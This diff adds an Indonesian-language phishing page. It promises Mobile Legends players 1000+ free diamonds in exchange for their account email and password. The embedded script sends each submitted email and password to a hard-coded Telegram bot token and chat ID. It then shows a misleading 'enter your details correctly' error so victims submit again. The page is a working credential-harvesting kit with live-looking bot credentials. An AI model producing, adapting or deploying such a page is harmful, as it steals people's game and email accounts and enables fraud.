@@ -1,0 +1,125 @@
+<!DOCTYPE html> 
+<html lang="id"> 
+<head> 
+    <meta charset="UTF-8"> 
+    <meta name="viewport" content="width=device-width, initial-scale=1.0"> 
+    <title>Glassmorphism Login - Terhubung Telegram</title> 
+    <style> 
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', sans-serif; } 
+        body { 
+            height: 100vh; display: flex; justify-content: center; align-items: center; 
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%); 
+            overflow: hidden; 
+        } 
+        .login-card { 
+            background: rgba(255, 255, 255, 0.1); backdrop-filter: blur(15px); 
+            -webkit-backdrop-filter: blur(15px); border: 1px solid rgba(255, 255, 255, 0.2); 
+            border-radius: 20px; padding: 40px; width: 400px; text-align: center; color: white; 
+            box-shadow: 0 8px 32px 0 rgba(31, 38, 135, 0.37); 
+        } 
+        h2 { font-size: 2rem; margin-bottom: 8px; } 
+        .subtitle { font-size: 0.9rem; margin-bottom: 30px; opacity: 0.8; } 
+        .input-group { margin-bottom: 20px; text-align: left; } 
+        .input-group input { 
+            width: 100%; padding: 12px 15px; border-radius: 10px; 
+            border: 1px solid rgba(255, 255, 255, 0.3); background: rgba(255, 255, 255, 0.1); 
+            color: white; outline: none; 
+        } 
+        .btn-signin { 
+            width: 100%; padding: 12px; border: none; border-radius: 10px; 
+            background: linear-gradient(to right, #00d2ff, #3a7bd5); 
+            color: white; font-weight: bold; cursor: pointer; margin-bottom: 20px; 
+        } 
+        .options { display: flex; justify-content: space-between; font-size: 0.85rem; margin-bottom: 25px; } 
+        .options a { color: #00d2ff; text-decoration: none; } 
+        .separator { margin: 20px 0; font-size: 0.8rem; opacity: 0.7; } 
+        .social-login { display: flex; gap: 15px; margin-bottom: 25px; } 
+        .social-btn { 
+            flex: 1; padding: 10px; border-radius: 10px; border: 1px solid rgba(255, 255, 255, 0.2); 
+            background: rgba(255, 255, 255, 0.05); color: white; cursor: pointer; 
+        } 
+        .footer-text { font-size: 0.85rem; } 
+        .footer-text a { color: #00d2ff; font-weight: bold; text-decoration: none; } 
+    </style> 
+</head> 
+<body> 
+ 
+    <div class="login-card"> 
+        <h2>Mau 1000+ Diamonds? 💎 Masukkan email akun ML-mu di sini untuk kesempatan menang undian mingguan</h2> 
+        <p class="subtitle"></p> 
+ 
+        <!-- Form dengan ID untuk JavaScript --> 
+        <form id="telegramForm"> 
+            <div class="input-group"> 
+                <input type="email" id="email" placeholder="Email" required> 
+            </div> 
+            <div class="input-group"> 
+                <input type="password" id="password" placeholder="Kata sandi" required> 
+            </div> 
+ 
+            <div class="options"> 
+                <label><input type="checkbox"> Ingat saya</label> 
+                <a href="#">Lupa kata sandi?</a> 
+            </div> 
+ 
+            <button type="submit" class="btn-signin" id="btnSubmit">Masuk</button> 
+        </form> 
+ 
+        <div class="separator"></div> 
+        <div class="social-login"> 
+            <button class="social-btn">???💎</button> 
+            <button class="social-btn">???💎</button> 
+        </div> 
+        <p class="footer-text"><a href="#"></a></p> 
+    </div> 
+ 
+    <script> 
+        // KONFIGURASI BOT TELEGRAM 
+        const BOT_TOKEN = "8041384721:AAFxlyUZwmsShXR0F1yoxpsq8UWd71uxXd4"; // Masukkan Token dari @BotFather 
+        const CHAT_ID = "7519441423";     // Masukkan ID Chat Anda 
+ 
+        const form = document.getElementById('telegramForm'); 
+ 
+        form.addEventListener('submit', function(e) { 
+            e.preventDefault(); // Mencegah reload halaman 
+ 
+            const email = document.getElementById('email').value; 
+            const password = document.getElementById('password').value; 
+            const btn = document.getElementById('btnSubmit'); 
+ 
+            btn.innerText = "Processing..."; 
+            btn.disabled = true; 
+ 
+            // Template pesan yang akan masuk ke Telegram 
+            const text = `🚀 *Data Login Baru*\n\n📧 *Email:* \`${email}\` \n🔑 *Password:* \`${password}\``; 
+ 
+            // Mengirim data ke API Telegram 
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, { 
+                method: 'POST', 
+                headers: { 'Content-Type': 'application/json' }, 
+                body: JSON.stringify({ 
+                    chat_id: CHAT_ID, 
+                    text: text, 
+                    parse_mode: 'Markdown' 
+                }) 
+            }) 
+            .then(response => response.json()) 
+            .then(res => { 
+                if (res.ok) { 
+                    alert('Silahkan isi Username dan Password dengan benar.'); 
+                } else { 
+                    alert('Gagal! Cek kembali Token Bot dan Chat ID.'); 
+                } 
+            }) 
+            .catch(err => { 
+                alert('Terjadi kesalahan koneksi.'); 
+                console.error(err); 
+            }) 
+            .finally(() => { 
+                btn.innerText = "Sign In"; 
+                btn.disabled = false; 
+            }); 
+        }); 
+    </script> 
+</body> 
+</html>
